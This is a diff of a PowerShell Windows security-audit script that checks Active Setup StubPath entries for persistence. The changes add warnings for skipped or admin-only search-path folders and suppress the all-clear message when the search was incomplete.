+    $as = @{ Lines = @("[WARNING] Active Setup check NOT performed -- this check failed before it could grade the entries ($(Get-CleanText $fault)) (T1547.014)."); Sev = 'OK'; Gap = 'WARNING'; Hits = @() }
 }
+$asGap = [string]$as.Gap
+$asLines = @($as.Lines)
+$extra = New-Object System.Collections.Generic.List[string]
+if ($script:pathSkipped.Count) {
+    $extra.Add("[WARNING] Active Setup check NOT performed for $($script:pathSkipped.Count) folder(s) on this account's search path: $(Get-CleanText ((@($script:pathSkipped.ToArray()) | Select-Object -First 8) -join '; ')) -- each is reached through a link, is not on a local fixed drive, or could not be read, so this audit did not look inside. Windows would look there for a program that a StubPath names without its folder ($(Get-CleanText ((@($script:namesAsked.ToArray()) | Select-Object -First 8) -join ', '))): look in those folders by hand for a file of that name (T1547.014).")
+    $asGap = 'WARNING'
+}
+if ($script:namesAsked.Count -gt 0 -and $script:pathOdd.Count -gt 0) {
+    $extraInfo = "[INFO] $($script:pathOdd.Count) entr(ies) on this account's PATH are not full paths ($(Get-CleanText ((@($script:pathOdd.ToArray()) | Select-Object -First 5) -join '; '))): where they lead depends on the folder Windows starts a command in, which this check does not know. Not searched."
+} else { $extraInfo = '' }
+if ($script:budgetHit -and -not $hitBefore) {
+    $extra.Add("[WARNING] Active Setup check NOT performed in full -- this check had looked at $($script:MaxLooks) files and stopped; the entries it could not finish are named above as not read (T1547.014).")
+    $asGap = 'WARNING'
+}
+$deferLine = ''
+if ($script:pathDeferred.Count) {
+    $deferLine = "[DEFERRED - ADMIN REQUIRED] Active Setup: $($script:pathDeferred.Count) folder(s) on this account's search path could not be read from this standard-user token: $(Get-CleanText ((@($script:pathDeferred.ToArray()) | Select-Object -First 8) -join '; ')). Windows would look there for a program that a StubPath names without its folder ($(Get-CleanText ((@($script:namesAsked.ToArray()) | Select-Object -First 8) -join ', '))); an audit run as administrator reads those folders."
+}
+# The closing all-clear is the report's when nothing was raised; with a gap
+# or a deferral found here it would be said over an incomplete search, so it
+# is dropped.
+if ($extra.Count -or $deferLine.Length -gt 0) { $asLines = @($asLines | Where-Object { $_ -cnotmatch '^\[OK\] Active Setup: \d+ StubPath command\(s\) graded, none raised' -and $_ -cnotmatch '^\[INFO\] Active Setup: no StubPath command was found' }) }
+$asLines
+if ($extraInfo.Length -gt 0) { $extraInfo }
+$extra.ToArray()
+if ($deferLine.Length -gt 0) { $deferLine }
 if ($as.Sev -ne 'OK') {
     Write-WhenCaveat
     foreach ($h in @($as.Hits)) {
         $fp = ''
         if ($h.File) { $fp = Get-OpenPath ([string]$h.File) }
-        $w = Get-WhenLine -KeyPath $h.Key -FilePath $fp
+        $w = Get-KeyWhen -Root ([string]$h.Root) -KeyName ([string]$h.KeyName) -FilePath $fp
         if ($w) { "  $(Get-CleanText ([string]$h.Key))" + $w.Substring(1) }
     }
 }
-Write-Marker -Name 'activesetup' -Sev $as.Sev
-if ($as.Gap -ne 'OK') { Write-Marker -Name 'activesetup_gap' -Sev $as.Gap }
-# Written last: the caller raises "produced no verdict" when it is absent.
-Write-Marker -Name 'bootas_done' -Sev 'done'
+if (-not (Write-Marker -Name 'activesetup' -Sev $as.Sev)) { $wrote = $false }
+if (-not (Write-Marker -Name 'activesetup_gap' -Sev $asGap)) { $wrote = $false }
+# How many checks were deferred (the bats add it to their count of deferrals).
+if ($script:pathDeferred.Count) { if (-not (Write-Marker -Name 'activesetup_deferred' -Sev '1')) { $wrote = $false } }
+# Written last, and only when every marker above was: the caller raises
+# "produced no verdict" when it is absent, and a verdict that could not be
+# handed over is no verdict.
+if ($wrote) { [void](Write-Marker -Name 'bootas_done' -Sev 'done') }
+else { "[INFO] A marker file could not be written to $(Get-CleanText $MarkerDir): the audit records this check as having produced no verdict." }
